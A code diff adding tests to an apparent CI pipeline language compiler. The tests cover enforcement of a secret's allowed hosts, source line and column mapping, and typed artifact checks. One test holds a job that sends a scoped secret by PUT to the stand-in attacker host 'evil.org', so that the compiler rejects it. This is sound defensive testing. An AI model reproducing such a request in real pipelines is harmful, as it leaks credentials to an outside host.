@@ -64,3 +64,34 @@ test("deterministic least-privilege shim and graph", () => {
   );
   assert.doesNotMatch(yaml, /NPM_TOKEN|--approve/);
 });
+test("literal requests are constrained before execution", () => {
+  const source =
+    'secret T { hosts ["example.org"]; methods [PUT] }\njob Push { secrets [T]; timeout "5 seconds"; run(ctx) { try ctx.request("T","PUT","https://evil.org/","") } }';
+  assert.equal(lower({ source }).diagnostics[0]?.code, "CI1009");
+  assert.deepEqual(
+    lower({ source: source.replace("evil.org", "example.org") }).diagnostics,
+    [],
+  );
+});
+test("multiline schema and inline expressions keep original lines and columns", () => {
+  const source =
+    'artifact DataSet { type schema {\n value: string\n }; path "dist/**" }\njob Read { timeout "5 seconds"; run(ctx) { const n: number = "bad" } }';
+  const result = lower({ source });
+  assert.equal(result.code.split("\n")[1], " value: string");
+  const line = source.split("\n")[3],
+    column = line.indexOf("n: number") + 1;
+  assert.throws(
+    () => compile([{ ...analyze({ source, fileName: "inline.ci" }) }]),
+    (e) => e.message.includes("inline.ci(4," + column + ")"),
+  );
+});
+test("typed artifacts catch incorrect producer and consumer fields", () => {
+  const source =
+    'artifact Bundle { type schema { count: number }; path "dist/**" }\njob A { timeout "2 seconds"; produces Bundle; run(ctx) { return { count:"wrong" } } }\njob B { timeout "1 second"; needs [A]; consumes [Bundle]; run(ctx) { ctx.log(ctx.artifacts.Bundle.missing) } }';
+  assert.throws(
+    () => compile([analyze({ source, fileName: "artifact.ci" })]),
+    (e) =>
+      e.message.includes("artifact.ci(2,") &&
+      e.message.includes("artifact.ci(3,"),
+  );
+});
